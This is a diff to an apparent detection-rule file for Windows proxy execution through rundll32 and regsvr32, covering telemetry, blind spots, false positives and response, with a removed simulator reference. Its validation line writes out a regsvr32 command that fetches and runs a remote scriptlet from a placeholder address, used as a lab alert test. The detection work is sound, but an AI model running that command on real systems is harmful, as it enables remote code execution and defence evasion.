@@ -30,7 +30,7 @@ ads:
   technical: Sysmon EventID 1 Image and CommandLine. Follow-up network connections (EventID 3) from these binaries raise confidence.
   blindspots: Renamed copies of the binaries; other proxies (msiexec, installutil, odbcconf); DLLs placed in Program Files by an attacker with admin rights.
   falsepositives: Some per-user application installers run rundll32 against DLLs in AppData (meeting clients, printer utilities). Review and exclude by full DLL path, never by folder.
-  validation: regsvr32 /s /n /u /i:http://198.51.100.1/a.sct scrobj.dll on a lab host; expect an alert. Simulator — S18 #9806, S28 #102806, S18 #9803.
+  validation: regsvr32 /s /n /u /i:http://198.51.100.1/a.sct scrobj.dll on a lab host; expect an alert.
   priority: High.
   response: Capture the script or DLL, check its network contacts, isolate if a second stage ran.
   resources: "Playbook: Endpoint malware and ransomware."
